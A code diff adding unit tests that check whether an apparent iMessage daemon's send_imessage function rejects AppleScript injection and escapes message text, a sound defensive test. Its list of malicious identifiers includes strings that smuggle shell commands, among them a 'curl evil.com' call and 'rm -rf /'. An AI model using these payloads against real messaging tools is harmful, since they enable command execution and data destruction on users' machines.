@@ -106,3 +106,48 @@ def test_poll_skips_own_messages(tmp_path: Path) -> None:
         chat_identifier="+15551234567",
     )
     assert len(messages) == 0
+
+
+def test_send_imessage_rejects_applescript_injection():
+    from unittest.mock import patch
+    from openjarvis.channels.imessage_daemon import send_imessage
+
+    malicious_identifiers = [
+        'attacker"\ndo shell script "curl evil.com"\nset x to "',
+        '+15551234567\nset x to 1',
+        '+15551234567\r\ndo shell script "rm -rf /"',
+        '+15551234567"; beep; --',
+        'victim\\"; do shell script \\"id\\"',
+        'user@example.com\x00',
+        'user@example.com\x1b[31m',
+        '',
+        '   ',
+    ]
+
+    with patch("subprocess.run") as mock_subproc:
+        for bad_id in malicious_identifiers:
+            res = send_imessage(bad_id, "Hello")
+            assert res is False, f"send_imessage did not reject malicious identifier: {bad_id!r}"
+        assert mock_subproc.call_count == 0, "subprocess.run was invoked for malicious chat_identifier!"
+
+
+def test_send_imessage_valid_escaping():
+    from unittest.mock import MagicMock, patch
+    from openjarvis.channels.imessage_daemon import send_imessage
+
+    mock_proc = MagicMock()
+    mock_proc.returncode = 0
+    mock_proc.stderr = ""
+
+    with patch("subprocess.run", return_value=mock_proc) as mock_subproc:
+        res = send_imessage("+15551234567", 'He said "Hello \\ World"\r\nNext line')
+        assert res is True
+        assert mock_subproc.call_count == 1
+        args, kwargs = mock_subproc.call_args
+        cmd = args[0]
+        assert cmd[0] == "osascript"
+        assert cmd[1] == "-e"
+        script = cmd[2]
+        assert 'participant "+15551234567"' in script
+        assert 'He said \\"Hello \\\\ World\\"' in script
+        assert "\r" not in script
